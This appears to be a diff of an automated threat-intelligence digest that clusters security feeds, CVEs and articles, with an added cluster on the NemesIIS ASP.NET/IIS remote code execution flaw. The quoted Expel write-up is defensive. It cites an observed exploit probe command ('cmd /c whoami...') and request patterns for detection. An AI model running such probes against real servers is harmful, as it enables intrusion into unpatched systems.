 - **Krebs on Security** (practitioner_analysis)
   - URL: https://krebsonsecurity.com/feed/
   - Status: ok
@@ -869,7 +869,7 @@
   - URL: https://socket.dev/api/blog/feed.atom
   - Status: ok
   - Item count: 10
-  - In window count: 5
+  - In window count: 4
 - **tl;dr sec** (practitioner_analysis)
   - URL: https://tldrsec.com/feed.xml
   - Status: ok
@@ -885,21 +885,21 @@
   - Status: ok
   - Item count: 10
   - In window count: 1
-- **Mimecast** (vendor_research_secondary)
-  - URL: https://www.mimecast.com/blog/rss/
-  - Status: parse_error
-  - Item count: 0
-  - In window count: 0
 - **SecurityScorecard** (vendor_research_secondary)
   - URL: https://securityscorecard.com/feed/
   - Status: ok
   - Item count: 1
   - In window count: 0
+- **Mimecast** (vendor_research_secondary)
+  - URL: https://www.mimecast.com/blog/rss/
+  - Status: parse_error
+  - Item count: 0
+  - In window count: 0
 - **Aikido Security** (software_supply_chain)
   - URL: https://www.aikido.dev/blog/rss.xml
   - Status: ok
   - Item count: 100
-  - In window count: 11
+  - In window count: 12
 - **Risky Business News** (practitioner_analysis)
   - URL: https://risky.biz/feeds/risky-business-news/
   - Status: ok
@@ -919,7 +919,7 @@
   - URL: https://www.stepsecurity.io/blog/rss.xml
   - Status: ok
   - Item count: 100
-  - In window count: 12
+  - In window count: 7
 - **Seqrite** (vendor_research_secondary)
   - URL: https://www.seqrite.com/blog/feed/
   - Status: ok
@@ -929,9 +929,9 @@
   - URL: https://threatmon.io/feed/
   - Status: ok
   - Item count: 10
-  - In window count: 3
-- **Elastic Security Labs** (detection_response_operations)
-  - URL: https://www.elastic.co/security-labs/rss/feed.xml
+  - In window count: 5
+- **CloudSEK** (vendor_research_secondary)
+  - URL: https://www.cloudsek.com/blog/rss.xml
   - Status: ok
   - Item count: 100
   - In window count: 4
@@ -940,8 +940,8 @@
   - Status: ok
   - Item count: 50
   - In window count: 3
-- **CloudSEK** (vendor_research_secondary)
-  - URL: https://www.cloudsek.com/blog/rss.xml
+- **Elastic Security Labs** (detection_response_operations)
+  - URL: https://www.elastic.co/security-labs/rss/feed.xml
   - Status: ok
   - Item count: 100
   - In window count: 4
@@ -949,7 +949,7 @@
   - URL: https://www.zscaler.com/blogs/feeds
   - Status: ok
   - Item count: 50
-  - In window count: 12
+  - In window count: 13
 - **WatchGuard - Secplicity** (vendor_research_secondary)
   - URL: https://www.watchguard.com/wgrd-security-hub/secplicity-blog/feed
   - Status: ok
@@ -1020,27 +1020,31 @@
   - https://www.darkreading.com/vulnerabilities-threats/cisa-adds-critical-azure-api-flaw-kev-catalog
   - https://krebsonsecurity.com/2026/12/microsoft-patches-1300-flaws-warns-of-exchange-zero-day/
 
-### active exploitation targeting Microsoft SharePoint
+### Microsoft SharePoint active exploitation
 - Anchor signal: Microsoft SharePoint
 - Theme key: microsoft-sharepoint
 - Cluster count: 3
-- Article count: 15
-- Cohesion: 0.254
+- Article count: 19
+- Cohesion: 0.2
 - Shared strong signals: Microsoft SharePoint
 - Member CVEs: (none)
 - Also targets: (none)
 - Dominant features:
   - threat_categories: active_exploitation
   - affected_products: Microsoft SharePoint
-  - urgency_signals: preauth_unauth
-- Cluster IDs: 0c745c5279, b92177540d, 73aaefb3ea
+  - urgency_signals: actively_exploited, preauth_unauth
+- Cluster IDs: a55ca5c310, b92177540d, 73aaefb3ea
 - Links:
+  - https://expel.com/blog/nemesiis-iis-asp-net-rce/
   - https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework
   - https://gbhackers.com/critical-microsoft-iis-nemesiis-vulnerability/
   - https://thehackernews.com/2026/12/critical-microsoft-aspnet-flaw-enables.html
   - https://www.wiz.io/blog/cve-2026-142748-asp-net-framework-remote-code-execution-vulnerability
   - https://www.ncsc.gov.uk/news/active-exploitation-of-vulnerability-affecting-microsoft-net-framework-aspnet
   - https://cyber.gc.ca/en/alerts-advisories/al26-030-critical-vulnerability-impacting-microsoft-net-framework-aspnet-cve-2026-142748
+  - https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet
+  - https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748
+  - https://sra.io/blog/nemesiis-one-unauthenticated-web-request-can-run-code-on-iis-servers/
   - https://www.aikido.dev/blog/nemesiis
   - https://www.greynoise.io/blog/threatwatch-nemesiis-cve-2026-142748-tracker
   - https://www.helpnetsecurity.com/2026/12/09/nemesiis-cve-2026-142748-december-2026-patch-tuesday/
@@ -1049,6 +1053,91 @@
   - https://securityaffairs.com/205030/security/microsoft-december-patch-tuesday-fixes-1329-vulnerabilities-including-two-zero-days.html
   - https://www.darkreading.com/vulnerabilities-threats/cisa-adds-critical-azure-api-flaw-kev-catalog
   - https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135333
+
+### Cisco vulnerability activity
+- Anchor signal: Cisco
+- Theme key: cisco
+- Cluster count: 3
+- Article count: 6
+- Cohesion: 0.368
+- Shared strong signals: Cisco
+- Member CVEs: (none)
+- Also targets: (none)
+- Dominant features:
+  - affected_products: Cisco
+  - cve_ids: CVE-2026-131530
+- Cluster IDs: ae8b5d2517, 22c511c036, d56fb99af1
+- Links:
+  - https://blog.talosintelligence.com/microsoft-patch-tuesday-for-december-2026/
+  - https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-esa-code-inj-8zUTerfW?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Cisco%20Secure%20Email%20Gateway%20Code%20Injection%20Vulnerability%26vs_k=1
+  - https://blogs.jpcert.or.jp/en/2026/12/cjdoor.html
+  - https://cyber.gc.ca/en/alerts-advisories/cisco-security-advisory-av26-1250
+
+### active exploitation targeting Microsoft Windows
+- Anchor signal: Microsoft Windows
+- Theme key: microsoft-windows
+- Cluster count: 2
+- Article count: 24
+- Cohesion: 0.237
+- Shared strong signals: Microsoft Windows
+- Member CVEs: (none)
+- Also targets: (none)
+- Dominant features:
+  - threat_categories: active_exploitation
+  - affected_products: Microsoft Windows
+  - urgency_signals: preauth_unauth
+- Cluster IDs: a55ca5c310, 480a419669
+- Links:
+  - https://expel.com/blog/nemesiis-iis-asp-net-rce/
+  - https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework
+  - https://gbhackers.com/critical-microsoft-iis-nemesiis-vulnerability/
+  - https://thehackernews.com/2026/12/critical-microsoft-aspnet-flaw-enables.html
+  - https://www.wiz.io/blog/cve-2026-142748-asp-net-framework-remote-code-execution-vulnerability
+  - https://www.ncsc.gov.uk/news/active-exploitation-of-vulnerability-affecting-microsoft-net-framework-aspnet
+  - https://cyber.gc.ca/en/alerts-advisories/al26-030-critical-vulnerability-impacting-microsoft-net-framework-aspnet-cve-2026-142748
+  - https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet
+  - https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748
+  - https://sra.io/blog/nemesiis-one-unauthenticated-web-request-can-run-code-on-iis-servers/
+  - https://www.aikido.dev/blog/nemesiis
+  - https://www.greynoise.io/blog/threatwatch-nemesiis-cve-2026-142748-tracker
+  - https://www.helpnetsecurity.com/2026/12/09/nemesiis-cve-2026-142748-december-2026-patch-tuesday/
+  - https://www.securityweek.com/microsoft-nemesiis-vulnerability-exploited-within-hours-of-disclosure/
+  - https://www.bleepingcomputer.com/news/security/nemesiis-flaw-exposes-microsoft-iis-servers-to-zero-click-attacks/
+  - https://orca.security/resources/blog/iis2bleed-windows-http-sys-flaw-chains-memory-leak-into-unauthenticated-rce-on-iis-servers/
+  - https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-139923
+  - https://thehackernews.com/2026/12/iis2bleed-researchers-turn-75-rated.html
+  - https://www.bleepingcomputer.com/news/security/windows-iis2bleed-flaw-lets-hackers-steal-aspnet-keys-gain-rce/
+  - https://securityaffairs.com/205069/hacking/iis2bleed-how-an-http-2-crash-in-windows-became-remote-code-execution-on-iis.html
+
+### CVE-2026-142748 exploitation activity
+- Anchor signal: CVE-2026-142748
+- Theme key: cve-2026-142748
+- Cluster count: 2
+- Article count: 19
+- Cohesion: 0.5
+- Shared strong signals: CVE-2026-142748
+- Member CVEs: (none)
+- Also targets: (none)
+- Dominant features:
+  - cve_ids: CVE-2026-142748
+- Cluster IDs: a55ca5c310, 8ba25d556e
+- Links:
+  - https://expel.com/blog/nemesiis-iis-asp-net-rce/
+  - https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework
+  - https://gbhackers.com/critical-microsoft-iis-nemesiis-vulnerability/
+  - https://thehackernews.com/2026/12/critical-microsoft-aspnet-flaw-enables.html
+  - https://www.wiz.io/blog/cve-2026-142748-asp-net-framework-remote-code-execution-vulnerability
+  - https://www.ncsc.gov.uk/news/active-exploitation-of-vulnerability-affecting-microsoft-net-framework-aspnet
+  - https://cyber.gc.ca/en/alerts-advisories/al26-030-critical-vulnerability-impacting-microsoft-net-framework-aspnet-cve-2026-142748
+  - https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet
+  - https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748
+  - https://sra.io/blog/nemesiis-one-unauthenticated-web-request-can-run-code-on-iis-servers/
+  - https://www.aikido.dev/blog/nemesiis
+  - https://www.greynoise.io/blog/threatwatch-nemesiis-cve-2026-142748-tracker
+  - https://www.helpnetsecurity.com/2026/12/09/nemesiis-cve-2026-142748-december-2026-patch-tuesday/
+  - https://www.securityweek.com/microsoft-nemesiis-vulnerability-exploited-within-hours-of-disclosure/
+  - https://www.bleepingcomputer.com/news/security/nemesiis-flaw-exposes-microsoft-iis-servers-to-zero-click-attacks/
+  - https://cyber.gc.ca/en/alerts-advisories/microsoft-security-advisory-december-2026-monthly-rollup-av26-1243
 
 ### CVE-2026-145705 exploitation activity
 - Anchor signal: CVE-2026-145705
@@ -1065,8 +1154,8 @@
 - Cluster IDs: 480a419669, c00d32730e
 - Links:
   - https://orca.security/resources/blog/iis2bleed-windows-http-sys-flaw-chains-memory-leak-into-unauthenticated-rce-on-iis-servers/
-  - https://thehackernews.com/2026/12/iis2bleed-researchers-turn-75-rated.html
   - https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-139923
+  - https://thehackernews.com/2026/12/iis2bleed-researchers-turn-75-rated.html
   - https://www.bleepingcomputer.com/news/security/windows-iis2bleed-flaw-lets-hackers-steal-aspnet-keys-gain-rce/
   - https://securityaffairs.com/205069/hacking/iis2bleed-how-an-http-2-crash-in-windows-became-remote-code-execution-on-iis.html
   - https://krebsonsecurity.com/2026/12/microsoft-patches-1300-flaws-warns-of-exchange-zero-day/
@@ -1109,24 +1198,6 @@
   - https://orca.security/resources/blog/10-veeam-and-openemr-vulnerabilities-under-active-exploitation-in-multi-stage-attacks/
   - https://thehackernews.com/2026/12/hackers-exploit-10-veeam-and-openemr.html
 
-### CVE-2026-114938 exploitation activity
-- Anchor signal: CVE-2026-114938
-- Theme key: cve-2026-114938
-- Cluster count: 2
-- Article count: 6
-- Cohesion: 0.455
-- Shared strong signals: CVE-2026-114938
-- Member CVEs: (none)
-- Also targets: (none)
-- Dominant features:
-  - cve_ids: CVE-2026-114938
-- Cluster IDs: c59b1aff7a, 0d226560e2
-- Links:
-  - https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-05
-  - https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nov2026-java-rce-eCa6ss9z?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerability%20in%20Oracle%20OpenJDK%20(Java4Shell)%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1
-  - https://isc.sans.edu/diary/rss/33576
-  - https://www.crowdstrike.com/en-us/blog/crowdstrike-observed-llm-assisted-campaign-against-apereo-cas/#new_tab
-
 ### CVE-2026-123007 exploitation activity
 - Anchor signal: CVE-2026-123007
 - Theme key: cve-2026-123007
@@ -1134,63 +1205,6 @@
 - Article count: 6
 - Cohesion: 0.325
 - Shared strong signals: CVE-2026-123007
-- Member CVEs: (none)
-- Also targets: (none)
-- Dominant features:
-  - cve_ids: CVE-2026-113425, CVE-2026-121810, CVE-2026-123007, CVE-2026-123633, CVE-2026-123634
-- Cluster IDs: e6d3825450, ec2d838b3e
-- Links:
-  - https://asec.ahnlab.com/en/96989/
-  - https://orca.security/resources/blog/21-year-old-linux-kernel-flaw-enables-firewall-bypass-via-crafted-ipv6-packets/
-  - https://thehackernews.com/2026/12/linux-issues-2300-cve-notices-in-2.html
-  - https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-06
-  - https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1
-
-### CVE-2026-123633 exploitation activity
-- Anchor signal: CVE-2026-123633
-- Theme key: cve-2026-123633
-- Cluster count: 2
-- Article count: 6
-- Cohesion: 0.325
-- Shared strong signals: CVE-2026-123633
-- Member CVEs: (none)
-- Also targets: (none)
-- Dominant features:
-  - cve_ids: CVE-2026-113425, CVE-2026-121810, CVE-2026-123007, CVE-2026-123633, CVE-2026-123634
-- Cluster IDs: e6d3825450, ec2d838b3e
-- Links:
-  - https://asec.ahnlab.com/en/96989/
-  - https://orca.security/resources/blog/21-year-old-linux-kernel-flaw-enables-firewall-bypass-via-crafted-ipv6-packets/
-  - https://thehackernews.com/2026/12/linux-issues-2300-cve-notices-in-2.html
-  - https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-06
-  - https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1
-
-### CVE-2026-121810 exploitation activity
-- Anchor signal: CVE-2026-121810
-- Theme key: cve-2026-121810
-- Cluster count: 2
-- Article count: 6
-- Cohesion: 0.325
-- Shared strong signals: CVE-2026-121810
-- Member CVEs: (none)
-- Also targets: (none)
-- Dominant features:
-  - cve_ids: CVE-2026-113425, CVE-2026-121810, CVE-2026-123007, CVE-2026-123633, CVE-2026-123634
-- Cluster IDs: e6d3825450, ec2d838b3e
-- Links:
-  - https://asec.ahnlab.com/en/96989/
-  - https://orca.security/resources/blog/21-year-old-linux-kernel-flaw-enables-firewall-bypass-via-crafted-ipv6-packets/
-  - https://thehackernews.com/2026/12/linux-issues-2300-cve-notices-in-2.html
-  - https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-06
-  - https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1
-
-### CVE-2026-123634 exploitation activity
-- Anchor signal: CVE-2026-123634
-- Theme key: cve-2026-123634
-- Cluster count: 2
-- Article count: 6
-- Cohesion: 0.325
-- Shared strong signals: CVE-2026-123634
 - Member CVEs: (none)
 - Also targets: (none)
 - Dominant features:
@@ -1222,20 +1236,45 @@
   - https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-06
   - https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1
 
+### CVE-2026-123634 exploitation activity
+- Anchor signal: CVE-2026-123634
+- Theme key: cve-2026-123634
+- Cluster count: 2
+- Article count: 6
+- Cohesion: 0.325
+- Shared strong signals: CVE-2026-123634
+- Member CVEs: (none)
+- Also targets: (none)
+- Dominant features:
+  - cve_ids: CVE-2026-113425, CVE-2026-121810, CVE-2026-123007, CVE-2026-123633, CVE-2026-123634
+- Cluster IDs: e6d3825450, ec2d838b3e
+- Links:
+  - https://asec.ahnlab.com/en/96989/
+  - https://orca.security/resources/blog/21-year-old-linux-kernel-flaw-enables-firewall-bypass-via-crafted-ipv6-packets/
+  - https://thehackernews.com/2026/12/linux-issues-2300-cve-notices-in-2.html
+  - https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-06
+  - https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1
+
 ## Forward signals
 
 ### Novelty
-- Novel cves: 1
-  - CVE-2026-12744 (first seen via BleepingComputer at 2026-12-09T10:50:25+00:00, cluster 341f3e3d59)
+- Novel cves: 7
+  - CVE-2026-146624 (first seen via AWS Security Bulletins at 2026-12-08T20:27:26+00:00, cluster be0916b3f6)
+  - CVE-2026-129557 (first seen via Canadian Centre for Cyber Security at 2026-12-09T19:06:39+00:00, cluster 786d60183d)
+  - CVE-2026-144435 (first seen via Canadian Centre for Cyber Security at 2026-12-09T19:06:39+00:00, cluster 786d60183d)
+  - CVE-2026-145717 (first seen via Canadian Centre for Cyber Security at 2026-12-09T19:06:39+00:00, cluster 786d60183d)
+  - CVE-2026-105482 (first seen via Cisco PSIRT at 2026-12-09T18:24:24+00:00, cluster bcd24745d5)
+  - CVE-2026-105483 (first seen via Cisco PSIRT at 2026-12-09T18:24:24+00:00, cluster bcd24745d5)
+  - CVE-2026-106069 (first seen via Cisco PSIRT at 2026-12-09T18:24:24+00:00, cluster bcd24745d5)
 - Novel actors: 0
 - Novel products: 0
 
 ### Velocity bursts (3)
-- **NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework**
-  - Cluster: 0c745c5279
+- **NemesIIS (CVE-2026-142748): Pre-auth RCE in IIS and ASP.NET**
+  - Cluster: a55ca5c310
   - Sources in window: 3
   - Window hours: 4.0
-  - Cohort count: 5
+  - Cohort count: 7
 - **Hackers stockpiled hundreds of GitHub accounts for months before flooding the site with malware**
   - Cluster: 6bcba7c697
   - Sources in window: 3
@@ -1256,15 +1295,15 @@
 - Pair: CVE-2026-139934 + Azure (cluster 89190a1d23, first observation: True)
 - Pair: CVE-2026-80325 + Azure (cluster 89190a1d23, first observation: True)
 - Pair: CVE-2026-80326 + Azure (cluster 89190a1d23, first observation: True)
+- Pair: CVE-2026-142748 + Microsoft SharePoint (cluster a55ca5c310, first observation: True)
+- Pair: CVE-2026-142748 + Microsoft Windows (cluster a55ca5c310, first observation: True)
 - Pair: CVE-2026-134149 + Microsoft Windows (cluster 480a419669, first observation: True)
 - Pair: CVE-2026-135308 + Microsoft Windows (cluster 480a419669, first observation: True)
 - Pair: CVE-2026-139923 + Microsoft Windows (cluster 480a419669, first observation: True)
 - Pair: CVE-2026-145705 + Microsoft Windows (cluster 480a419669, first observation: True)
-- Pair: CVE-2026-142748 + Microsoft SharePoint (cluster 0c745c5279, first observation: True)
 - Pair: CVE-2026-145693 + Azure (cluster 57a7d08831, first observation: True)
 - Pair: CVE-2026-145693 + Microsoft Entra (cluster 57a7d08831, first observation: True)
 - Pair: CVE-2026-20961 + Azure (cluster 57a7d08831, first observation: True)
-- Pair: CVE-2026-20961 + Microsoft Entra (cluster 57a7d08831, first observation: True)
 
 ### Drift (1)
 - **ShinyHunters** (cluster 52a6e5549f)
@@ -1281,6 +1320,7 @@
 - cve_ids: CVE-2026-114938 (weeks observed: 4, cluster c59b1aff7a)
 - cve_ids: CVE-2026-119618 (weeks observed: 4, cluster 25779ecf76)
 - cve_ids: CVE-2026-20362 (weeks observed: 4, cluster efaeb0549c)
+- cve_ids: CVE-2026-111497 (weeks observed: 4, cluster bcd24745d5)
 - cve_ids: CVE-2026-113425 (weeks observed: 3, cluster e6d3825450)
 - cve_ids: CVE-2026-121810 (weeks observed: 3, cluster e6d3825450)
 - cve_ids: CVE-2026-120705 (weeks observed: 3, cluster 3edf338593)
@@ -1288,17 +1328,12 @@
 - cve_ids: CVE-2026-132165 (weeks observed: 3, cluster 3edf338593)
 - cve_ids: CVE-2026-136716 (weeks observed: 3, cluster 3edf338593)
 - cve_ids: CVE-2026-129448 (weeks observed: 3, cluster 25779ecf76)
-- cve_ids: CVE-2026-90436 (weeks observed: 3, cluster 25779ecf76)
 
 ### Tier inversion (10)
 - **IIS2Bleed: Windows HTTP.sys Flaw Chains Memory Leak Into Unauthenticated RCE on IIS Servers**
   - Cluster: 480a419669
   - Primary source: Orca Security Research
   - Strong signals: CVE-2026-134149, CVE-2026-135308, CVE-2026-139923, CVE-2026-145705
-- **Weekly Vulnerability Prioritization Report**
-  - Cluster: 3edf338593
-  - Primary source: Flashpoint
-  - Strong signals: CVE-2026-120705, CVE-2026-129243, CVE-2026-132165, CVE-2026-136716, CVE-2026-87887
 - **Hackers stockpiled hundreds of GitHub accounts for months before flooding the site with malware**
   - Cluster: 6bcba7c697
   - Primary source: Help Net Security
@@ -1306,7 +1341,7 @@
 - **CVE-2026-146623 - Unverified ownership of the CDK bootstrap asset S3 bucket in the Aspire.Hosting.AWS .NET package**
   - Cluster: be0916b3f6
   - Primary source: AWS Security Bulletins
-  - Strong signals: CVE-2026-141517, CVE-2026-142134, CVE-2026-144226, CVE-2026-146623
+  - Strong signals: CVE-2026-141517, CVE-2026-142134, CVE-2026-144226, CVE-2026-146623, CVE-2026-146624
 - **CVE-2026-128173 Microsoft Exchange Online Remote Code Execution Vulnerability**
   - Cluster: b517bffdd8
   - Primary source: Microsoft Security Update Guide
@@ -1331,10 +1366,14 @@
   - Cluster: 5e3d83d072
   - Primary source: Microsoft Security Update Guide
   - Strong signals: CVE-2026-122599, CVE-2026-139922
+- **Cisco Finesse Server-Side Request Forgery Vulnerability**
+  - Cluster: efaeb0549c
+  - Primary source: Cisco PSIRT
+  - Strong signals: CVE-2026-20362
 
 ## Clusters
 
-### Cluster a2d274da21 — score 57
+### Cluster a2d274da21 — score 56
 
 - Title: Actively Exploited Exchange OWA Flaw CVE-2026-145693 Has No Patch; CISA Sets December 10 Remediation Deadline
 - Source: Security Risk Advisors (detection_response_operations)
@@ -1461,6 +1500,122 @@ Two critical vulnerabilities (CVE-2026-80325, CVSS 9.9 and CVE-2026-80326, CVSS 
   - Link: https://thehackernews.com/2026/12/cisa-warns-of-3-critical-pingidm-and.html
   - Summary: The U.S. Cybersecurity and Infrastructure Security Agency (CISA) on Friday added three flaws impacting Ping Identity PingIDM (formerly ForgeRock Identity Management) and Microsoft Azure API Management to its Known Exploited Vulnerabilities (KEV) catalog, giving federal agencies time till December 7, 2026, to patch them. The vulnerabilities are listed below - CVE-2026-80325 (CVSS score: 9.3)
 
+### Cluster a55ca5c310 — score 42
+
+- Title: NemesIIS (CVE-2026-142748): Pre-auth RCE in IIS and ASP.NET
+- Source: Expel (detection_response_operations)
+- Published: 2026-12-09T19:46:27+00:00
+- Link: https://expel.com/blog/nemesiis-iis-asp-net-rce/
+- Fetch status: ok
+- Member count: 16
+- Corroborating source count: 15
+- Strong signals: CVE-2026-142748
+
+#### Cluster taxonomy (union across members)
+- threat_categories: active_exploitation
+- affected_products: Microsoft SharePoint, Microsoft Windows
+- cve_ids: CVE-2026-142748
+- urgency_signals: actively_exploited, no_patch_yet, poc_available, preauth_unauth
+- content_type: news_report, vulnerability_disclosure
+- confidence_tier: tier_1_government, tier_1_offensive_research, tier_2_operator, tier_4_news, tier_5_chatter
+
+#### Primary article taxonomy
+- threat_categories: active_exploitation
+- affected_products: Microsoft Windows
+- cve_ids: CVE-2026-142748
+- urgency_signals: actively_exploited, preauth_unauth, poc_available
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_2_operator
+
+#### Summary
+
+```
+NemesIIS is a critical flaw in classic ASP.NET on IIS that Microsoft patched December 8. A public PoC exists, and Expel is seeing related activity.
+```
+
+#### Full body
+
+```
+BLOG | RAPID RESPONSE NemesIIS (CVE-2026-142748): Pre-auth RCE in IIS and ASP.NET Subscribe × By Christine Billie Published: December 9, 2026 • 4 minute read NemesIIS (CVE-2026-142748) is a critical vulnerability in classic ASP.NET on .NET Framework that lets an unauthenticated attacker run code on an IIS server with a single HTTP request. Searchlight Cyber named it, and Microsoft patched it on December 8, 2026. A public exploit exists, and researchers report attacks in the wild. TL;DR If you run internet-facing IIS with classic ASP.NET on .NET Framework, install Microsoft’s December 8, 2026, update and restart now. NemesIIS (CVE-2026-142748) needs no login, and Searchlight says a default IIS and ASP.NET install is exposed. A public proof of concept exists, and Searchlight and watchTowr report NemesIIS exploitation as of December 9. As of December 9, 2026, Expel has opened 25 investigations across 25 customers where w3wp.exe launched a command prompt running whoami . Windows Server 2012 and 2012 R2 are reported vulnerable to NemesIIS but have no listed Microsoft update. NemesIIS can be hard to scope. At one Expel customer, EDR raised one alert for four hosts showing the same behavior, and authorized testing can look identical to an attack. How does NemesIIS work? An attacker sends one HTTP request to an IIS server that runs classic ASP.NET on .NET Framework. No login or user interaction is needed. Searchlight says it tested on a fresh Windows install with IIS and ASP.NET enabled and the default site unchanged. Akamai says the code runs as the app’s IIS worker process. On the host, the first sign may be w3wp.exe starting cmd.exe or another shell. Picus points to a few patterns in the request itself: a cookieless token like (X( or (S( at the start of the path, /…/ segments, encoded curly quotes, and WinSxS or aspnet_webadmin paths. Variants may not match these patterns, and logs may show them decoded. Which systems are affected, and what fixes it? Tenable and Precursor list .NET Framework 3.5 and 4.6.2 through 4.8.1 on Windows 10, Windows 11, and Windows Server 2016 through 2025 as affected. Tenable and Akamai say ASP.NET Core, .NET Core, and .NET 5+ are not affected. Searchlight says Windows Server 2012 and 2012 R2 are also vulnerable. Precursor notes Microsoft lists no update for them. Tenable says the fix is Microsoft’s December 8 .NET Framework update, then a restart. Microsoft lists no workaround. Are attackers exploiting NemesIIS? Tenable reports that VulnCheck published a PoC on December 8, and Searchlight’s December 9 writeup includes the working exploit request. Searchlight says GreyNoise recorded in-the-wild exploitation. Tenable reports that watchTowr said it’s observing in-the-wild attempts, and Precursor says those came from its honeypots. watchTowr hasn’t published source IPs, volumes, or samples. Microsoft’s advisory still says “not exploited,” and Tenable says it’s not in CISA KEV as of December 9 (Precursor’s check covers the catalog through December 8). Both may change. What has Expel seen? As of December 9, Expel has opened 25 investigations across 25 customers where w3wp.exe launched a command prompt running whoami . The alerts we received show cmd /c whoami&echo RCE:&set /a <8-digit number>-1 . This comes from Expel’s own alerts, not public reporting. At least three were confirmed as customer security testing. We’re reviewing the rest for follow-on activity, and we’ve contained hosts at several customers. What don’t we know? We don’t yet know how widespread exploitation is, who’s behind it, or whether any attacker has done more than run test commands. No public exposure counts or attribution exist. What does the threat intel say? NemesIIS is a vulnerability, not a named actor, and no attribution is public. None of the sources we reviewed list IPs, domains, or hashes, so detection rests on behavior. Process: Precursor lists w3wp.exe starting shells or other unexpected programs, and Kevin Beaumont also advises
+```
+
+#### Corroborating sources (15)
+
+- **Expel** (detection_response_operations)
+  - Title: NemesIIS (CVE-2026-142748): Pre-auth RCE in IIS and ASP.NET
+  - Published: 2026-12-09T19:46:27+00:00
+  - Link: https://expel.com/blog/nemesiis-iis-asp-net-rce/
+  - Summary: NemesIIS is a critical flaw in classic ASP.NET on IIS that Microsoft patched December 8. A public PoC exists, and Expel is seeing related activity.
+- **Rapid7** (offensive_vulnerability_research)
+  - Title: NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework
+  - Published: 2026-12-09T10:44:57+00:00
+  - Link: https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework
+  - Summary: Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states t
+- **GBHackers** (cyber_news_breach_reporting)
+  - Title: Critical Microsoft IIS NemesIIS Vulnerability Actively Exploited in the Wild
+  - Published: 2026-12-09T12:28:49+00:00
+  - Link: https://gbhackers.com/critical-microsoft-iis-nemesiis-vulnerability/
+  - Summary: Security researchers reported attempts to exploit the NemesIIS vulnerability on December 9, 2026, just one day after Microsoft released a patch for a critical remote code execution flaw affecting Internet Information Services (IIS) servers running classic ASP.NET. This vulnerability, tracked as CVE-2026-142748, has a CVSS base score of 9.8 and allows an attacker to execute […] The post Critical Microsoft IIS NemesIIS Vulnerability Actively Exploited in the Wild appeared first on GBHackers Security | #1 Globally Trusted Cyber Security News Platform .
+- **The Hacker News** (cyber_news_breach_reporting)
